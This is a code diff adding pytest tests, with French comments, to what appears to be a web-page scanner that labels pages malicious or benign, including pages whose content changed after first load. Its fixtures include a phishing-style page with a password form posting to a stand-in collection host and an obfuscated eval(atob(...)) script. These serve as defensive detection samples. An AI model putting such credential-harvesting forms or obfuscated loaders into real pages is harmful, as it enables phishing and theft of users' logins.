@@ -220,3 +220,38 @@ def test_signs_of_hidden_code_weigh_where_they_were_calibrated(html, verdict, si
     assert page_verdict(html.encode(), scan, NOTHING_OBSERVED) == verdict
     present = {k for k, (on, _) in extract_signals(scan.findings, [], [], DomInfo()).items() if on}
     assert present == signals
+
+
+_TRAP = ('<p>verify your account</p><form action="https://collecte.example/p"><input type="password"></form>'
+         "<script>eval(atob('eA=='))</script>")
+_PLAIN = b"<p>Une page ordinaire</p>"
+
+
+@pytest.mark.parametrize("shown,first_url,verdict,source", [
+    (_TRAP, "https://page.test/", "malicious", "initial"),                  # effacé
+    (_TRAP, "https://page.test/#a", "malicious", "initial"),                # une ancre n'est pas un départ
+    (_TRAP, "https://avant.test/", "malicious", "https://avant.test/"),     # parti ailleurs
+    ("<script>eval(atob('eA=='))</script>", "https://page.test/", "malicious", None),
+    # Le code d'une AUTRE page n'accuse pas celle d'arrivée : même règle que pour une iframe.
+    ("<script>eval(atob('eA=='))</script>", "https://avant.test/", "benign", None),
+])
+def test_what_the_page_showed_first_counts(shown, first_url, verdict, source):
+    from runner_recon.report import NOTHING_OBSERVED, dom_info, page_verdict, scan_page, with_earlier
+    last = (_PLAIN, "", "https://page.test/")
+    observed = with_earlier(NOTHING_OBSERVED, (shown.encode(), "", first_url), last)
+    assert page_verdict(_PLAIN, scan_page(_PLAIN, observed), observed) == verdict
+    assert [f["source"] for f in dom_info(_PLAIN, "", last[2], observed=observed).forms] == ([source] if source else [])
+
+
+def test_an_unchanged_or_unread_first_document_adds_nothing():
+    from runner_recon.report import NOTHING_OBSERVED, with_earlier
+    last = (_PLAIN, "", "https://page.test/")
+    for first in (last, (b"", "", "https://page.test/")):
+        assert with_earlier(NOTHING_OBSERVED, first, last) is NOTHING_OBSERVED
+
+
+def test_the_same_clue_in_both_states_is_listed_once():
+    from runner_recon.report import NOTHING_OBSERVED, scan_page, with_earlier
+    last = (_TRAP.encode() + b"<p>suite</p>", "", "https://page.test/")
+    observed = with_earlier(NOTHING_OBSERVED, (_TRAP.encode(), "", last[2]), last)
+    assert len(scan_page(last[0], observed).findings) == len(scan_page(last[0], NOTHING_OBSERVED).findings)
